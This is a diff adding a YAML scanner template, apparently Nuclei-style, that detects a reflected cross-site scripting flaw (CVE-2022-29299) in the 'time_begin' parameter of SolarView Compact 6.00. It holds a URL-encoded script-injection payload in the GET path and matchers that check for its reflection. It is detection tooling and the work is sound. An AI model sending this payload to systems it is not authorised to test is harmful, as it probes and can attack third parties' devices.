@@ -1,0 +1,41 @@
+id: solarview-compact-time-begin-xss
+name: SolarView Compact 6.00 - 'time_begin' Cross-Site Scripting
+author: For3stCo1d
+severity: medium
+description: SolarView Compact version 6.00 contains a cross-site scripting vulnerability in the 'time_begin' parameter to Solar_History.php.
+tags:
+- xss
+- solarview
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/50967
+- https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2022-29299
+- https://github.com/ARPSyndicate/cvemon
+- https://github.com/ARPSyndicate/kenzer-templates
+info:
+  remediation: 'To mitigate this vulnerability, it is recommended to implement proper input validation and sanitization techniques to prevent the execution of malicious scripts.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /Solar_History.php?time_begin=xx%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E%3C%22&time_end=&event_level=0&event_pcs=1&search_on=on&search_off=on&word=hj%27&sort_type=0&record=10&command=%95%5C%8E%A6
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <script>alert(document.domain)</script><"">
+    - /Solar_History.php" METHOD="post">
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
